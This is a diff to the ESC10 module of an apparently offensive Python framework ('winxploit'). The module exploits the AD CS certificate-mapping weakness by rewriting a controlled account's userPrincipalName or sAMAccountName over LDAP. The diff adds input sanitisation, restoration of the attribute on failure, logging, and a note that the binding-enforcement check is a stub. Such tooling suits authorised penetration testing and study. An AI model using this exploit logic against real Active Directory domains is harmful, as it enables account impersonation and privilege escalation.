@@ -50,6 +50,8 @@ There are two sub-variants:
 
 from __future__ import annotations
 
+import contextlib
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -69,6 +71,9 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 
 class ESC10Module(BaseModule):
@@ -378,6 +383,19 @@ class ESC10Module(BaseModule):
             output_lines.append("=" * 72)
 
         except Exception as exc:
+            if attribute_modified:
+                with contextlib.suppress(Exception):
+                    if variant == "ESC10A":
+                        original = f"{controlled}@{domain}"
+                        await self._modify_attribute(
+                            session, controlled, "userPrincipalName",
+                            original, domain, rhost,
+                        )
+                    else:
+                        await self._modify_attribute(
+                            session, controlled, "sAMAccountName",
+                            controlled, domain, rhost,
+                        )
             return ModuleResult.failure(
                 error=f"ESC10 exploitation failed: {exc}",
                 output="\n".join(output_lines),
@@ -426,19 +444,26 @@ class ESC10Module(BaseModule):
         dc: str,
     ) -> bool:
         """Modify an LDAP attribute on an account."""
-        base_dn = ",".join(f"DC={p}" for p in domain.split("."))
-        username = self.get_option("USERNAME")
-        password = self.get_option("PASSWORD") or ""
+        # Sanitize all user-controlled inputs to prevent command injection
+        s_dc = sanitize_command_arg(dc)
+        s_domain = sanitize_command_arg(domain)
+        s_username = sanitize_command_arg(self.get_option("USERNAME"))
+        s_password = sanitize_command_arg(self.get_option("PASSWORD") or "")
+        s_account = sanitize_command_arg(account)
+        s_attribute = sanitize_command_arg(attribute)
+        s_value = sanitize_command_arg(value)
+
+        base_dn = ",".join(f"DC={p}" for p in s_domain.split("."))
         cmd = (
             f"python3 -c \""
             f"import ldap3; "
-            f"s = ldap3.Server('{dc}', get_info=ldap3.ALL); "
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password}', auto_bind=True); "
-            f"c.search('{base_dn}', '(sAMAccountName={account})', "
+            f"s = ldap3.Server('{s_dc}', get_info=ldap3.ALL); "
+            f"c = ldap3.Connection(s, user='{s_domain}\\\\{s_username}', "
+            f"password='{s_password}', auto_bind=True); "
+            f"c.search('{base_dn}', '(sAMAccountName={s_account})', "
             f"attributes=['distinguishedName']); "
             f"dn = str(c.entries[0].entry_dn) if c.entries else ''; "
-            f"c.modify(dn, {{'{attribute}': [(ldap3.MODIFY_REPLACE, ['{value}'])]}}) "
+            f"c.modify(dn, {{'{s_attribute}': [(ldap3.MODIFY_REPLACE, ['{s_value}'])]}}) "
             f"if dn else None; "
             f"print('OK' if c.result['result'] == 0 else 'FAIL')"
             f"\""
@@ -447,13 +472,20 @@ class ESC10Module(BaseModule):
             result = await session.execute(cmd)
             stdout = result.stdout if hasattr(result, "stdout") else str(result)
             return "OK" in stdout
-        except Exception:
+        except Exception as exc:
+            logger.error("Failed to modify %s on %s: %s", attribute, account, exc)
             return False
 
     async def _check_binding_enforcement(
         self, session: Any, dc: str,
     ) -> int | None:
-        """Check StrongCertificateBindingEnforcement registry value."""
+        """Check StrongCertificateBindingEnforcement registry value.
+
+        Note: Currently returns the default value (1 = compatibility mode)
+        because remote registry querying is not yet implemented.  A future
+        update will read the actual registry key via impacket RRP.
+        """
+        s_dc = sanitize_command_arg(dc)
         cmd = (
             "python3 -c \""
             "from impacket.dcerpc.v5 import rrp; "
@@ -463,8 +495,14 @@ class ESC10Module(BaseModule):
         try:
             await session.execute(cmd)
             # Default is 1 (compatibility) unless explicitly set to 2
+            logger.warning(
+                "StrongCertificateBindingEnforcement check not fully "
+                "implemented; assuming default value 1 (compatibility) "
+                "for DC %s", s_dc,
+            )
             return 1
-        except Exception:
+        except Exception as exc:
+            logger.error("Binding enforcement check failed for %s: %s", dc, exc)
             return None
 
     def _build_wrapper(self) -> CertipyWrapper:
